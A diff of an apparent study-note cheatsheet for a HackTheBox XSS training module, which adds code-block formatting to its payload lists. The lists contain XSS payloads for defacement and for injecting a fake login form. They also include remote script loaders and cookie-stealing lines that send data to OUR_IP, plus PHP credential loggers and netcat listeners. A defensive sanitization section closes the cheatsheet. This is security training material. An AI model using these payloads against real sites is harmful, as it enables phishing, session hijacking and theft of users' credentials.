@@ -26,26 +26,36 @@ Covers Cross-Site Scripting end-to-end: what XSS is and why its risk (low direct
 ## Tools & Commands
 Official module cheatsheet plus commands demonstrated across all sections:
 
-```
 ### Basic XSS payloads (proof of concept)
+
+```
 <script>alert(window.origin)</script>                                                 # confirms exact origin executing (important w/ cross-domain iframes)
 <plaintext>                                                                             # fallback if alert() is blocked -- halts HTML rendering from that point
 <script>print()</script>                                                                # fallback -- pops native print dialog, rarely blocked
 <img src="" onerror=alert(window.origin)>                                              # HTML-event-based payload (bypasses innerHTML blocking <script> execution)
+```
 
 ### Page defacement (demonstrating impact)
+
+```
 <script>document.body.style.background = "#141d2b"</script>                           # change background color
 <script>document.body.background = "https://www.hackthebox.eu/images/logo-htb.svg"</script>   # change background image
 <script>document.title = 'HackTheBox Academy'</script>                                 # change page title
 <script>document.getElementsByTagName('body')[0].innerHTML = 'text'</script>           # overwrite the entire page body
 <script>document.getElementById('urlform').remove();</script>                          # remove a specific HTML element (e.g. the legit form, during phishing cleanup)
 $("#todo").html('New Text');                                                           # jQuery equivalent for text replacement (requires jQuery already loaded on the page)
+```
 
 ### Phishing -- fake login form injection
+
+```
 document.write('<h3>Please login to continue</h3><form action=http://OUR_IP><input type="username" name="username" placeholder="Username"><input type="password" name="password" placeholder="Password"><input type="submit" name="submit" value="Login"></form>');document.getElementById('urlform').remove();
 # append a trailing <!-- after the payload to comment out any leftover original HTML
+```
 
 ### Remote script loading / Blind XSS detection (name the path after the field being tested)
+
+```
 <script src="http://OUR_IP/script.js"></script>                                        # load and execute a remote script
 <script src=http://OUR_IP/username></script>                                           # Blind XSS: if OUR_IP/username gets hit, the username field is vulnerable
 '><script src=http://OUR_IP></script>                                                  # quote-breakout variant
@@ -53,16 +63,25 @@ document.write('<h3>Please login to continue</h3><form action=http://OUR_IP><inp
 javascript:eval('var a=document.createElement(\'script\');a.src=\'http://OUR_IP\';document.body.appendChild(a)')   # javascript: URI variant
 <script>function b(){eval(this.responseText)};a=new XMLHttpRequest();a.addEventListener("load", b);a.open("GET", "//OUR_IP");a.send();</script>   # raw XHR variant
 <script>$.getScript("http://OUR_IP")</script>                                          # jQuery variant
+```
 
 ### Session hijacking / cookie theft
+
+```
 document.location='http://OUR_IP/index.php?c='+document.cookie;                       # exfiltrate cookie via navigation (visibly redirects victim -- more suspicious)
 new Image().src='http://OUR_IP/index.php?c='+document.cookie;                          # exfiltrate cookie via invisible image request (preferred, stealthier)
+```
 
 ### Payload delivery infrastructure
+
+```
 sudo nc -lvnp 80                                                                        # listener to catch exfiltrated data (e.g. cookies) -- can't complete real HTTP exchange cleanly
 sudo php -S 0.0.0.0:80                                                                  # quick PHP web server to host a remote script / log requests properly
+```
 
 ### PHP credential/cookie logging receivers
+
+```
 # Phishing credential logger (index.php):
 #   if (isset($_GET['username']) && isset($_GET['password'])) {
 #       fputs(fopen("creds.txt","a+"), "Username: {$_GET['username']} | Password: {$_GET['password']}\n");
@@ -74,12 +93,18 @@ sudo php -S 0.0.0.0:80                                                          
 #           fputs(fopen("cookies.txt","a+"), "Victim IP: {$_SERVER['REMOTE_ADDR']} | Cookie: " . urldecode($value) . "\n");
 #       }
 #   }
+```
 
 ### Automated discovery
+
+```
 git clone https://github.com/s0md3v/XSStrike.git && cd XSStrike && pip install -r requirements.txt
 python xsstrike.py -u "http://SERVER_IP:PORT/index.php?task=test"                       # run XSStrike against a parameterized URL
+```
 
 ### Prevention (defender-side code patterns)
+
+```
 /^(([^<>()[\]\\.,;:\s@\"]+(\.[^<>()[\]\\.,;:\s@\"]+)*)|(\".+\"))@(...)$/                 # front-end email format validation regex example
 DOMPurify.sanitize(dirty)                                                                # front-end/back-end (Node) JS sanitization
 filter_var($_GET['email'], FILTER_VALIDATE_EMAIL)                                        # back-end (PHP) input validation
